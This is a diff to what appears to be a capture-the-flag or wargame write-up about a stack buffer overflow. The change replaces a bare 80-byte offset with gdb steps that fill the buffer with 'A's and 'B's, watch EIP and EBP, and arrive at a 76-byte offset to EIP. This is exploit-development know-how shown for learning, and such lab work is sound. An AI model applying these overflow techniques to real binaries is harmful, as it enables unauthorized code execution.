@@ -36,15 +36,49 @@ A ROP gadget is used to bypass the binary's address validation filter.
 
 ## Step 0 – Determine the Buffer Offset
 
-The exact distance between the beginning of the input buffer and the saved Return Address (`EIP`) must first be identified.
+The exact distance between the beginning of the user-controlled buffer and the saved Return Address (`EIP`) must be identified.
 
-Through stack analysis and debugging, the offset is determined to be:
+This offset may be calculated through:
 
-```text
-80 bytes
+- disassembly analysis
+- debugger inspection
+
+With `gdb` we need to run
+
+```bash
+gdb ./level1
 ```
 
-This means that 80 bytes of input are required before the saved instruction pointer is overwritten.
+and inside the debugger
+
+```bash
+run <<< $(python -c 'print("A"*76 + "BBBB")')
+```
+
+where 76 is an arbitraty number. The aim is to see when the buffer overflows. So we can start with a lower number here and slowly raise it until we reached the buffer size. 
+
+When after executing the command 
+
+```bash
+info registers
+```
+
+the value `eip            0xb7e45400	0xb7e45400 <__libc_start_main+32>` is visible, the buffer was not yet overwritten. With the multiple `A`'s with 4 times `B` in the input we want to see something like 
+
+```bash
+ebp            0x41414141	0x41414141
+[...]
+eip            0x42424242	0x42424242
+```
+
+`41` indicates the `A`'s and `42` the `B`'s of the input. The buffer has a length of 72 bytes, the ebp of 4 bytes and the eip also of 4 bytes.
+
+For this binary, the offset to the instruction pointer is determined to be:
+
+```text
+76 bytes
+```
+This will overwrite the buffer and ebp. Our next goal is now to identify the address that we want to overwrite eip with.
 
 ---
 
